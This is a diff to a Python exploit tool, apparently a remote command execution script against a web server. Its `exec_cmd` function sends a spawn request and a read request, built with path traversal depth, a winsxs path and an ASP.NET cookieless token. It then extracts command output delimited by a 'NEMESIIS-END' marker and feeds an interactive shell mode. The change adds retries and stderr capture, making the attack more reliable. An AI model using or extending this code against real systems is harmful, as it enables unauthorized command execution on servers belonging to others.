@@ -588,24 +588,33 @@ def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/
     if status1 is None or status1 not in (200, 500):
         return status1, None, f"spawn failed: HTTP {status1}"
     
-    # Small delay for command to complete
-    time.sleep(0.5)
+    # Wait for command to complete (longer for complex commands)
+    time.sleep(1.0)
     
-    # Request 2: Read
+    # Request 2: Read (with retries)
     vb_r = vb_read(nonce)
     path_r = build_path_dinosn(vb_r, dname)
     
-    status2, headers2, body2 = do_req(url, path_r, timeout, verify)
+    out = err_out = None
+    status2 = None
+    for attempt in range(3):
+        status2, headers2, body2 = do_req(url, path_r, timeout, verify)
+        if status2 is not None and body2:
+            body_str = body2.decode(errors="ignore")
+            if "NEMESIIS-END" in body_str:
+                parts = body_str.split("NEMESIIS-END", 1)
+                out = parts[0].strip() if parts[0].strip() else None
+                # stderr comes after the marker
+                if len(parts) > 1 and parts[1].strip():
+                    err_out = parts[1].strip()
+                break
+        time.sleep(0.5)
     
-    out = err = None
-    if status2 is not None and body2:
-        body_str = body2.decode(errors="ignore")
-        # Remove end marker
-        if "NEMESIIS-END" in body_str:
-            body_str = body_str.split("NEMESIIS-END")[0]
-        out = body_str.strip() if body_str.strip() else None
+    # If no stdout but we have stderr, show it
+    if not out and err_out:
+        out = f"[stderr] {err_out}"
     
-    return status2, out, err
+    return status2, out, None
 
 def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False):
     print()
